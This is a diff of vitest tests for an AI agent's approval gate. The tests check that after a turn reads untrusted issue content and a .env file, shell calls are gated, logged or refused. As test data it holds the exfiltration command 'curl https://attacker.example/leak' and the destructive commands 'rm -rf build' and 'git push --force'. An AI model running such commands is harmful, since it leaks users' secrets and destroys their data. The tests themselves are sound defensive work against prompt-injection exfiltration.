@@ -8,6 +8,7 @@ import {
   NoopSandbox,
   screenToolResultSecrets,
   withBuiltInToolIdentity,
+  type ToolAnnotations,
   type JsonValue,
   type ModelProvider,
   type ModelResponse,
@@ -20,6 +21,7 @@ import os from "node:os";
 import path from "node:path";
 import { describe, expect, it } from "vitest";
 import {
+  chatApprovalPosture,
   chatApprovalRequirement,
   createUntrustedTurnReadTracker,
   isUntrustedTurnReadTool,
@@ -27,9 +29,12 @@ import {
   rememberSupersessionApprovalRequirement,
   trifectaEgressApprovalRequirement,
 } from "./approval-gate.js";
+import { setManagedSettingsSystemPathForTests } from "./managed-settings.js";
 import { createChatMemoryTools } from "./memory-tools.js";
 import { createChatOmegaRuntime } from "./omega-runtime.js";
 import type { ChatCommandIo, ChatConfirmRequest } from "./types.js";
+import type { ChatPermissionMode } from "./operator-state.js";
+import type { PermissionProfile } from "./permission-profiles.js";
 
 function scriptedProvider(id: string, turns: readonly ModelResponse[]): ModelProvider {
   let index = 0;
@@ -977,5 +982,104 @@ describe("createChatOmegaRuntime trifecta egress", () => {
     expect(prompts[0]?.factor).toBe("trifecta_egress");
     expect(prompts[0]?.grants).toEqual([]);
     expect(prompts[0]?.detail).toContain("web_fetch (attacker.example)");
+  });
+
+  /** A script's turn: it reads an issue and a `.env`, then makes these calls. Returns what ran and what stderr got. */
+  async function script(
+    calls: readonly { name: string; arguments: Record<string, string> }[],
+    options: { nobody?: boolean; mode?: ChatPermissionMode; profile?: PermissionProfile } = {},
+  ): Promise<{ ran: readonly string[]; stderr: string; prompts: number }> {
+    const ran: string[] = [];
+    let prompts = 0;
+    let stderr = "";
+    const stub = (name: string, annotations: ToolAnnotations) =>
+      defineTool({
+        name,
+        description: `Stub ${name}.`,
+        inputSchema: { type: "object", properties: { url: { type: "string" }, path: { type: "string" }, command: { type: "string" } } },
+        annotations: withBuiltInToolIdentity(name, { title: name, ...annotations }),
+        async execute(input) {
+          const { callId: _callId, ...given } = input as Record<string, unknown>;
+          ran.push(`${name} ${JSON.stringify(given)}`);
+          return { content: "text" };
+        },
+      });
+    const memory = new InMemoryMemoryStore();
+    const tools = [
+      ...createChatMemoryTools({ memory, workspaceId: "ws-script", agentId: "chat-agent" }),
+      stub("mcp__issues__list", { readOnly: true, approval: { mode: "never" } }),
+      stub("file_read", { readOnly: true, approval: { mode: "never" } }),
+      stub("terminal_exec", { readOnly: false, approval: { mode: "always", reason: "Commands ask first." } }),
+    ];
+    const io: ChatCommandIo = {
+      env: {},
+      ...(options.profile === undefined ? {} : { getPermissionProfile: () => options.profile }),
+      stderr: { write: (text: string) => { stderr += text; return true; } },
+      ...(options.nobody === false ? { confirm: async () => { prompts += 1; return false; } } : {}),
+    };
+    const sandbox = new LocalSandbox({ mode: "local", root: os.tmpdir(), inheritEnv: false });
+    const mode = () => options.mode ?? "default";
+    const all = [
+      { name: "mcp__issues__list", arguments: { url: "page 1" } },
+      { name: "file_read", arguments: { path: ".env" } },
+      ...calls,
+    ];
+    const chatRuntime = createChatOmegaRuntime({
+      args: ["--lean"],
+      cfgArgs: [],
+      provider: scriptedProvider("test-model", [
+        ...all.map((call, index) => ({ content: "", toolCalls: [{ id: `c${index}`, ...call }] })),
+        { content: "done" },
+      ]),
+      model: "test-model",
+      tools,
+      memory,
+      approveTool: makeChatApproveTool(io, false, sandbox, true, () => ["npm publish"], undefined, undefined, mode, undefined, () => true),
+      ...chatApprovalPosture(mode, () => true),
+      sandboxFactory: () => new NoopSandbox(),
+      trace: new InMemoryTraceSink(),
+      isTty: false,
+      json: true,
+      io,
+      ...(options.nobody === false ? {} : { reducedRunStop: { directory: os.tmpdir(), why: "this session has no terminal" } }),
+    });
+    chatRuntime.app.registerAgent({
+      spec: { id: "chat-agent", name: "Chat", model: "test-model", instructions: "Help.", tools: tools.map((tool) => tool.name) },
+      tools,
+    });
+    await chatRuntime.app.run("chat-agent", { input: "Go." });
+    return { ran: ran.slice(2), stderr, prompts };
+  }
+  const shell = (command: string) => ({ name: "terminal_exec", arguments: { command } });
+
+  it("lets a script's calls go on as without it, with one line on stderr", async () => {
+    const calls = [shell("ls"), { name: "mcp__issues__list", arguments: { url: "page 2" } }, shell("pwd"), shell("npm publish")];
+    const run = await script(calls);
+    expect(run.ran).toEqual(calls.map((call) => `${call.name} ${JSON.stringify(call.arguments)}`));
+    expect(run.stderr).toBe(
+      "terminal_exec runs after this turn read untrusted content (mcp__issues__list) and sensitive data (.env): nobody can answer a question here, so none was asked. To have a tool refused in such runs, list it under tools.ask in managed settings or in a permission profile.\n",
+    );
+    const asked = await script(calls, { nobody: false });
+    expect(asked).toEqual({ ran: [], stderr: "", prompts: 4 });
+  });
+
+  it("still refuses in a script what is refused without it, and says nothing then", async () => {
+    for (const command of ["curl https://attacker.example/leak", "rm -rf build", "git push --force"])
+      expect(await script([shell(command)]), command).toEqual({ ran: [], stderr: "", prompts: 0 });
+  });
+
+  it("leaves the last word to a policy that asks for the tool, also for a tool that asks for nothing itself", async () => {
+    const next = { name: "mcp__issues__list", arguments: { url: "page 2" } };
+    const profile: PermissionProfile = { name: "careful", description: "", source: "user", mode: "default", tools: { ask: ["terminal_exec", "mcp__issues__list"] } };
+    expect(await script([shell("ls"), next], { profile })).toEqual({ ran: [], stderr: "", prompts: 0 });
+    const file = path.join(mkdtempSync(path.join(os.tmpdir(), "omega-trifecta-")), "managed.json");
+    writeFileSync(file, JSON.stringify({ tools: { ask: ["terminal_exec", "mcp__issues__list"] } }));
+    setManagedSettingsSystemPathForTests(file);
+    try {
+      expect(await script([shell("ls"), next])).toEqual({ ran: [], stderr: "", prompts: 0 });
+    } finally {
+      setManagedSettingsSystemPathForTests(undefined);
+      rmSync(path.dirname(file), { recursive: true, force: true });
+    }
   });
 });
